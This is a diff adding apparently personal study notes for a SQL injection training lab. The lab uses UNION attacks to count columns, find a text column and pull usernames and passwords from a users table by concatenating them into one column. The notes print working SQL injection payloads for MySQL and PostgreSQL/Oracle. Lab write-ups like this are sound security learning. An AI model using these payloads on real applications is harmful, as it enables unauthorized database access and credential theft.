@@ -153,3 +153,29 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 
 **4. Login:**
 *   Logged in as `administrator` using the extracted password to solve the lab.
+
+
+---
+
+## 🧪 Lab 10: SQL injection UNION attack, retrieving multiple values in a single column (Practitioner Level)
+**Concept:** Combining multiple pieces of data (like username and password) into a single column using string concatenation, when only one column is available to display text.
+
+**1. Determine Columns:**
+*   Payload tested: 
+    *   `' UNION SELECT NULL--+` (Error)
+    *   `' UNION SELECT NULL, NULL--+` (Success)
+    *   `' UNION SELECT NULL, NULL, NULL--+` (Error)
+*   Result: The table has exactly **2 columns**.
+
+**2. Find Text Column:**
+*   Payload: `' UNION SELECT NULL, 'abc'--+`
+*   Result: The 2nd column returns text.
+
+**3. Extract Data (Concatenation):**
+*   Since only the 2nd column can display text, we must combine the username and password.
+*   Payload (MySQL): `' UNION SELECT NULL, CONCAT(username, '~', password) FROM users--+`
+*   *(Alternative for PostgreSQL/Oracle: `' UNION SELECT NULL, username || '~' || password FROM users--+`)*
+*   Result: Retrieved `administrator~password`. Logged in to solve the lab.
+
+**Key Takeaway:**
+*   When there is only one text column available but multiple values to extract, use `CONCAT()` (MySQL) or `||` (PostgreSQL/Oracle) to join them together with a separator (like `~`).
